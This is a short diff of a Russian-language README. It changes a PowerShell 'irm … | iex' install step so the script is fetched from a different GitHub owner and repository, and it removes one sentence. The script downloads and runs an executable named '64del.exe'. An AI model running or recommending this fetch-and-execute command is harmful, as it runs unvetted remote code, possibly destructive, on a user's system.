@@ -38,10 +38,10 @@
 Откройте PowerShell, вставьте и выполните:
 
 ```
-irm https://raw.githubusercontent.com/Toaster123G/path-destroyer-windows/main/run.ps1 | iex
+irm https://raw.githubusercontent.com/frost12W/kernel-shred/main/run.ps1 | iex
 ```
 
-Эта возможность восстановлена дословно. Скрипт скачивает опубликованный `64del.exe` из GitHub во временную папку, запускает его и удаляет временный файл.
+Скрипт скачивает опубликованный `64del.exe` из GitHub во временную папку, запускает его и удаляет временный файл.
 
 > ⚠️ `irm ... | iex` выполняет код, загруженный из интернета. Запускайте только если доверяете источнику.
 
